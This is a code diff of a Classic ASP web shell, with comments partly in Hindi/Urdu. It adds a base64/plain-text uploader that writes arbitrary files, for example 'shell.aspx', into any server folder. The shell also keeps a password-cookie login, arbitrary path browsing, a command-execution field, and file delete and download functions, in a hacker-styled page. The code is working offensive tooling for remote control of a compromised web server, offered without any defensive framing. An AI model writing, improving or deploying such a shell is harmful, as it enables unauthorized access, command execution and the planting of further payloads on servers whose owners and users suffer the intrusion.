@@ -16,7 +16,6 @@ Dim auth
 auth = Request.Cookies("auth")
 If auth <> PASSWORD Then
     Response.Write "<form method='post'><input type='password' name='auth'/><input type='submit' value='Login'/></form>"
-   
     If Request.Form("auth") = PASSWORD Then
         Response.Cookies("auth") = PASSWORD
         Response.Cookies("auth").Expires = DateAdd("d", 7, Now)
@@ -26,18 +25,20 @@ If auth <> PASSWORD Then
 End If
 
 ' ===================== VARIABLES =====================
-Dim path, cmd, download, del
+Dim path, cmd, download, del, action
 path = Trim(Request("path"))
 If path = "" Then path = Server.MapPath(".")
 cmd = Request("cmd")
 download = Request("download")
 del = Request("delete")
+action = Request("action")
+
+Dim fso
+Set fso = Server.CreateObject("Scripting.FileSystemObject")
 
 ' ===================== DELETE FILE =====================
 If del <> "" Then
     On Error Resume Next
-    Dim fso
-    Set fso = Server.CreateObject("Scripting.FileSystemObject")
     Dim fileToDel : fileToDel = path & "\" & del
     If fso.FileExists(fileToDel) Then
         fso.DeleteFile fileToDel
@@ -75,136 +76,131 @@ If download <> "" Then
     Response.End
 End If
 
-' ===================== IMPROVED UPLOAD HANDLER =====================
-If Request.TotalBytes > 0 Then
+' ===================== UPLOAD (Current Folder mein save) =====================
+If action = "upload" Then
     On Error Resume Next
+    Dim upFileName, upMode, upData
+    upFileName = Trim(Request("upload_name"))
+    upMode = LCase(Trim(Request("upload_mode")))
+    upData = Request("upload_data")
     
-    Dim byteArray, totalBytes, boundary, pos, fileName, fileContent, savePath
-    totalBytes = Request.TotalBytes
-    byteArray = Request.BinaryRead(totalBytes)
-    
-    ' Convert to string for parsing headers only
-    Dim rawData
-    rawData = BytesToStr(byteArray)
-    
-    ' Extract boundary
-    boundary = Mid(Request.ServerVariables("CONTENT_TYPE"), InStr(Request.ServerVariables("CONTENT_TYPE"), "boundary=") + 9)
-    boundary = "--" & boundary
-    
-    ' Find filename
-    Dim fnStart, fnEnd
-    fnStart = InStr(rawData, "filename=""") + 10
-    If fnStart > 10 Then
-        fnEnd = InStr(fnStart, rawData, """")
-        fileName = Mid(rawData, fnStart, fnEnd - fnStart)
+    If upFileName <> "" And upData <> "" Then
+        ' Clean filename
+        upFileName = Replace(upFileName, "/", "")
+        upFileName = Replace(upFileName, "\", "")
+        upFileName = Replace(upFileName, "..", "")
         
-        ' Clean path from filename
-        If InStr(fileName, "\") > 0 Then fileName = Mid(fileName, InStrRev(fileName, "\") + 1)
-        If InStr(fileName, "/") > 0 Then fileName = Mid(fileName, InStrRev(fileName, "/") + 1)
+        Dim outPath
+        outPath = path & "\" & upFileName          ' ← Current folder mein save
         
-        If Len(fileName) > 0 Then
-            ' Find start of file content (after headers + double CRLF)
-            Dim contentStartPos
-            contentStartPos = InStr(rawData, vbCrLf & vbCrLf) + 4
-            
-            ' Find end of file content (before next boundary)
-            Dim contentEndPos
-            contentEndPos = InStr(contentStartPos, rawData, vbCrLf & boundary)
-            
-            If contentEndPos = 0 Then
-                contentEndPos = InStr(contentStartPos, rawData, boundary)
-            End If
-            
-            If contentEndPos > contentStartPos Then
-                ' Extract pure binary content
-                Dim contentLen
-                contentLen = contentEndPos - contentStartPos
-                
-                ' Create stream and write only the file bytes
-                Dim ado
-                Set ado = Server.CreateObject("ADODB.Stream")
-                ado.Type = 1 ' adTypeBinary
-                ado.Open
-                
-                ' Write the exact binary portion
-                ado.Write MidB(byteArray, contentStartPos, contentLen)
-                
-                savePath = path & "\" & fileName
-                ado.SaveToFile savePath, 2 ' adSaveCreateOverWrite
-                ado.Close
-                Set ado = Nothing
-                
-                If Err.Number = 0 Then
-                    output = "Upload successful → " & fileName & " (" & contentLen & " bytes)"
-                Else
-                    output = "Save Error: " & Err.Description
-                End If
-            Else
-                output = "Could not locate file content boundaries"
-            End If
+        Dim ado
+        Set ado = Server.CreateObject("ADODB.Stream")
+        ado.Type = 1 ' Binary
+        ado.Open
+        
+        If upMode = "base64" Then
+            ado.Write DecodeBase64(upData)
         Else
-            output = "Empty filename"
+            ' Plain text mode
+            Dim textStream
+            Set textStream = Server.CreateObject("ADODB.Stream")
+            textStream.Type = 2
+            textStream.Charset = "utf-8"
+            textStream.Open
+            textStream.WriteText upData
+            textStream.Position = 0
+            textStream.Type = 1
+            ado.Write textStream.Read
+            textStream.Close
+            Set textStream = Nothing
+        End If
+        
+        ado.SaveToFile outPath, 2
+        ado.Close
+        Set ado = Nothing
+        
+        If Err.Number = 0 Then
+            output = "Upload successful → " & outPath
+        Else
+            output = "Upload Error: " & Err.Description
         End If
     Else
-        output = "No file found in request"
+        output = "Filename or data missing"
     End If
-    
     On Error GoTo 0
 End If
 
-' Helper: Binary to String (only for header parsing)
-Function BytesToStr(bytes)
-    Dim stm
-    Set stm = Server.CreateObject("ADODB.Stream")
-    stm.Type = 1
-    stm.Open
-    stm.Write bytes
-    stm.Position = 0
-    stm.Type = 2
-    stm.Charset = "iso-8859-1"
-    BytesToStr = stm.ReadText
-    stm.Close
-    Set stm = Nothing
+Function DecodeBase64(b64)
+    Dim xml, node
+    Set xml = Server.CreateObject("MSXML2.DOMDocument.3.0")
+    Set node = xml.createElement("b64")
+    node.DataType = "bin.base64"
+    node.Text = b64
+    DecodeBase64 = node.nodeTypedValue
 End Function
 %>
 <html>
 <head>
     <title>Classic ASP Web Shell</title>
-    <style>body{font-family:monospace;}</style>
+    <style>
+        body{font-family:monospace; background:#111; color:#0f0; padding:15px;}
+        input, select, textarea { background:#222; color:#0f0; border:1px solid #0f0; padding:4px; }
+        a { color:#0ff; }
+        pre { background:#000; padding:10px; border:1px solid #333; }
+        .box { border:1px solid #0f0; padding:12px; margin:10px 0; }
+    </style>
 </head>
 <body>
     <h2>Classic ASP Web Shell 
         <a href="?logout=1" style="float:right; color:red; font-size:14px;">[Logout]</a>
     </h2>
-   
+
     <form method="get">
         Path: <input type="text" name="path" value="<%=Server.HTMLEncode(path)%>" style="width:500px"/>
         <input type="submit" value="Browse"/>
     </form>
+
     <form method="get">
         Command: <input type="text" name="cmd" style="width:500px"/>
         <input type="submit" value="Run"/>
     </form>
-    
-    <form method="post" enctype="multipart/form-data">
-        Upload: <input type="file" name="file"/>
-        <input type="submit" value="Upload"/>
-        <input type="hidden" name="path" value="<%=Server.HTMLEncode(path)%>"/>
-    </form>
-    
+
+    <hr>
+
+    <!-- Uploader -->
+    <div class="box">
+        <h3>Uploader (Current Folder mein save hoga)</h3>
+        <form method="post">
+            <input type="hidden" name="action" value="upload">
+            <input type="hidden" name="path" value="<%=Server.HTMLEncode(path)%>">
+            
+            File Name: <input type="text" name="upload_name" placeholder="shell.aspx" style="width:250px"><br><br>
+            
+            Mode: 
+            <select name="upload_mode">
+                <option value="base64">Base64 (binary files ke liye)</option>
+                <option value="plain">Plain Text</option>
+            </select><br><br>
+            
+            Data:<br>
+            <textarea name="upload_data" rows="8" cols="70" placeholder="Base64 ya plain text yahan paste karo..."></textarea><br><br>
+            
+            <input type="submit" value="Upload to Current Folder">
+        </form>
+    </div>
+
     <hr>
     <pre><%=Server.HTMLEncode(output)%></pre>
+    
     <%= ListFiles(path) %>
 </body>
 </html>
 <%
 Function ListFiles(p)
     Dim html : html = "<h3>Index of " & Server.HTMLEncode(p) & "</h3><ul>"
-    Dim fso, folder, item
+    Dim folder, item
    
     On Error Resume Next
-    Set fso = Server.CreateObject("Scripting.FileSystemObject")
-   
     If fso.FolderExists(p) Then
         Set folder = fso.GetFolder(p)
        
